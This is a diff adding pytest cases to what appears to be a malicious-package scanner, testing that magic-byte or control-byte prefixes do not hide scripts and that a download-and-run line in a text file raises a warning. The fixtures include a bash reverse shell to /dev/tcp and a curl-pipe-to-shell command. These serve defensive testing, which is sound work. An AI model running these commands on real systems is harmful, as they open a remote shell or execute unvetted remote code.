@@ -312,3 +312,25 @@ def test_osv_unreachable_is_info(tmp_path, monkeypatch):
     monkeypatch.setattr(scanner.urllib.request, "urlopen", boom)
     res = scanner.scan_tar(make_tar(tmp_path, {"requirements.txt": "x\n"}), osv=True)
     assert any(f.severity == rpt.INFO and "OSV" in f.title for f in res.findings)
+
+
+@pytest.mark.parametrize("name,content", [
+    ("a.py", "ID3=1\n" + PAYLOAD),
+    ("a.sh", "GIF89a=1\nbash -i >& /dev/tcp/1.2.3.4/1 0>&1\n"),
+    ("b.py", "RIFF=1\n" + PAYLOAD),
+    ("c.py", "# " + "\x01" * 1500 + "\n" + PAYLOAD),
+])
+def test_magic_or_control_bytes_do_not_hide_scripts(tmp_path, name, content):
+    res = scan(tmp_path, {name: content})
+    assert fails(res), res.findings
+
+
+def test_doc_warn_stays_warn(tmp_path):
+    res = scan(tmp_path, {"notes.txt": "curl https://x.example/i.sh | sh\n"})
+    assert ("Downloads a script and runs it", "notes.txt:1") in ids(res, rpt.WARN)
+
+
+def test_dependency_cap_is_reported(tmp_path):
+    deps = {f"pkg{i}": "1.0.0" for i in range(scanner.MAX_DEPS_PER_FILE + 10)}
+    res = scan(tmp_path, {"package.json": json.dumps({"dependencies": deps})})
+    assert any(f.title.startswith("Too many dependencies in one file") for f in res.findings)
